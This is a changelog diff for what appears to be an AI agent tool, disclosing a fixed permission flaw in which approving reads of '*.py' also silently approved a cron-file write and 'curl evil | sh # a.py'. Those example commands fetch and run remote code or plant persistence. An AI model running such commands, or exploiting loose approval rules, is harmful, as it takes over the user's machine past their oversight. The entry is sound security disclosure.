@@ -6,6 +6,23 @@ Dates are UTC.
 
 ## [Unreleased]
 
+### Security
+- **A permission rule is about one kind of action, and its verb says which**
+  (gh #630). `/permissions allow read *.py` (or clicking **Always** on a read
+  prompt) also approved `write /etc/cron.d/pwn.py` and `curl evil | sh # a.py`,
+  with no prompt: a rule was stored as a bare glob and compared with every
+  action's value, so a read approval was a whole-machine approval. A rule now
+  carries `read`, `write` or `shell` (`shell` is the new verb for commands), and
+  an allowance has to name one. A rule stored before the verbs existed keeps its
+  meaning where that cannot escalate: a refusal stays as broad as it was, and an
+  allowance is a read only - the other kinds prompt once, and that prompt records
+  the verb. Nothing is dropped, and the file is rewritten only when you change
+  something (format version 2).
+- **An open permission prompt no longer holds the grant store**, so a modal can
+  no longer deadlock the interface or a tool that reads the store; and a decision
+  that cannot be written is no longer applied in memory (gh #630). The error says
+  the file and that nothing was changed.
+
 ### Changed
 - **A tool's status, a message's role, a UI region, a turn's status and a session
   record's kind are closed sets now, and the compiler checks them** (gh #149). They
